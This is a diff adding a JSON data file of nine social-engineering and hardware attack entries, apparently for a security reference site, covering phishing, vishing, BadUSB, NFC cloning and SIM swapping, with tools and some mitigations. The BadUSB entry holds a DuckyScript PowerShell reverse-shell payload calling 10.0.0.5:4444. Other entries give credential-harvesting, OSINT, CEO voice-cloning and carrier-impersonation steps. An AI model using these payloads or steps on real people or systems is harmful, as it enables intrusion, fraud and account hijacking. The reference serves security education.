@@ -1,0 +1,101 @@
+[
+  {
+    "id": "phishing",
+    "cat": "social",
+    "name": "Phishing",
+    "diff": "easy",
+    "summary": "Deceptive emails tricking users into revealing sensitive information.",
+    "content": "<h2>Phishing</h2><p>Attackers masquerade as legitimate entities to steal credentials or deploy malware. The most common initial attack vector.</p><h2>Tools</h2><ul><li>Gophish - open-source phishing framework</li><li>SET (Social Engineering Toolkit)</li><li>Evilginx2 - reverse proxy framework</li></ul><h2>Example (SET)</h2><div class=\"cmd\">setoolkit > Social Engineering > Website Attack Vectors > Credential Harvesting > Site Cloner</div><h2>Mitigation</h2><ul><li>SPF, DKIM, DMARC</li><li>Security awareness training</li><li>FIDO2/WebAuthn 2FA</li></ul>",
+    "slug": "phishing",
+    "category": "social",
+    "severity": "Medium"
+  },
+  {
+    "id": "spearphishing",
+    "cat": "social",
+    "name": "Spear Phishing",
+    "diff": "medium",
+    "summary": "Targeted phishing customized for specific individuals using OSINT.",
+    "content": "<h2>Spear Phishing</h2><p>Uses OSINT to craft personalized emails targeting specific individuals. Success rates up to 90% vs 5% for generic phishing.</p><h2>OSINT Recon</h2><div class=\"cmd\">theHarvester -d target.com -l 200 -b linkedin<br>sherlock username<br>hunter.io/search/domain</div><h2>Steps</h2><ol><li>Gather intel from LinkedIn, company sites</li><li>Craft email referencing real projects/colleagues</li><li>Send from lookalike domain</li><li>Harvest credentials or deploy payload</li></ol>",
+    "slug": "spear-phishing",
+    "category": "social",
+    "severity": "Medium"
+  },
+  {
+    "id": "whaling",
+    "cat": "social",
+    "name": "Whaling",
+    "diff": "hard",
+    "summary": "Targeting high-profile executives with sophisticated attacks.",
+    "content": "<h2>Whaling</h2><p>Targets C-suite executives with highly crafted attacks exploiting their authority and access.</p><h2>Characteristics</h2><ul><li>Legal or compliance-themed emails</li><li>Urgent financial requests (CEO fraud/BEC)</li><li>Highly researched using SEC filings</li></ul><h2>Impact</h2><p>Losses exceeding $100M in documented cases.</p>",
+    "slug": "whaling",
+    "category": "social",
+    "severity": "Medium"
+  },
+  {
+    "id": "smishing",
+    "cat": "social",
+    "name": "Smishing",
+    "diff": "easy",
+    "summary": "SMS-based phishing attacks on mobile devices.",
+    "content": "<h2>Smishing (SMS Phishing)</h2><p>Attackers send text messages with malicious links, exploiting higher trust in SMS vs email.</p><h2>Common Lures</h2><ul><li>Package delivery notifications</li><li>Bank fraud alerts</li><li>Account verification requests</li></ul>",
+    "slug": "smishing",
+    "category": "social",
+    "severity": "Medium"
+  },
+  {
+    "id": "vishing",
+    "cat": "social",
+    "name": "Vishing",
+    "diff": "medium",
+    "summary": "Voice-based social engineering with AI voice cloning.",
+    "content": "<h2>Vishing (Voice Phishing)</h2><p>Phone calls with spoofed caller ID. Modern vishing uses AI voice cloning requiring seconds of audio.</p><h2>AI Voice Cloning</h2><div class=\"cmd\">curl -X POST https://api.elevenlabs.io/v1/text-to-speech/{voice_id} -H \"xi-api-key: $KEY\" -d '{\"text\":\"Hello, this is your CEO...\"}'</div><h2>Defense</h2><p>Verify via callback to official number. Use pre-arranged code words.</p>",
+    "slug": "vishing",
+    "category": "social",
+    "severity": "Medium"
+  },
+  {
+    "id": "badusb",
+    "cat": "social",
+    "name": "BadUSB",
+    "diff": "hard",
+    "summary": "Malicious USB devices emulating keyboards to execute commands.",
+    "content": "<h2>BadUSB</h2><p>A microcontroller appears as a USB keyboard typing payloads at high speed. Bypasses most software defenses.</p><h2>Hardware</h2><ul><li>USB Rubber Ducky (Hak5)</li><li>Raspberry Pi Pico (Pico-Ducky)</li><li>Flipper Zero</li></ul><h2>PowerShell Reverse Shell (DuckyScript)</h2><div class=\"cmd\">DELAY 1000<br>GUI r<br>DELAY 500<br>STRING powershell -NoP -NonI -W Hidden -Exec Bypass -c \"$c=New-Object Net.Sockets.TCPClient('10.0.0.5',4444);...\"<br>ENTER</div>",
+    "slug": "badusb",
+    "category": "social",
+    "severity": "Medium"
+  },
+  {
+    "id": "bluetooth",
+    "cat": "social",
+    "name": "Bluetooth Attack",
+    "diff": "hard",
+    "summary": "Exploiting Bluetooth protocol vulnerabilities (BlueBorne, KNOB).",
+    "content": "<h2>Bluetooth Attacks</h2><p>Attacks on Bluetooth stacks: BlueBorne, KNOB, BIAS.</p><h2>Types</h2><ul><li>BlueBorne - RCE via Bluetooth stack</li><li>KNOB - Key negotiation bypass</li><li>BlueJacking - unsolicited messages</li><li>BlueSnarfing - data access</li></ul><h2>Tools</h2><div class=\"cmd\">bluetoothctl scan on<br>git clone https://github.com/omegamen/BlueBorne<br>bettercap -eval \"set ble.show all; ble.scan\"</div>",
+    "slug": "bluetooth-attack",
+    "category": "social",
+    "severity": "Medium"
+  },
+  {
+    "id": "nfc",
+    "cat": "social",
+    "name": "NFC Attack",
+    "diff": "medium",
+    "summary": "Near Field Communication relay and cloning attacks.",
+    "content": "<h2>NFC Attacks</h2><p>Relay attacks, cloning, and data theft via contactless protocols.</p><h2>Hardware</h2><ul><li>Proxmark3 - RFID/NFC analysis and cloning</li><li>Flipper Zero - NFC read/clone/emulate</li></ul><h2>Proxmark3 Example</h2><div class=\"cmd\">hf mf auto<br>hf mf mifare --clone -c</div>",
+    "slug": "nfc-attack",
+    "category": "social",
+    "severity": "Medium"
+  },
+  {
+    "id": "simswap",
+    "cat": "social",
+    "name": "SIM Swapping",
+    "diff": "hard",
+    "summary": "Social engineering mobile carriers to hijack phone numbers.",
+    "content": "<h2>SIM Swapping</h2><p>Convincing carrier to transfer victim number to attacker SIM. Bypasses SMS 2FA.</p><h2>Process</h2><ol><li>Gather PII (SSN, DOB, address)</li><li>Call/visit carrier impersonating victim</li><li>Claim phone lost/stolen</li><li>Attacker receives all SMS</li></ol><h2>Defense</h2><ul><li>App-based 2FA (Authy, Google Authenticator)</li><li>Set carrier PIN/password</li><li>FIDO2 hardware keys</li></ul>",
+    "slug": "sim-swapping",
+    "category": "social",
+    "severity": "Medium"
+  }
+]
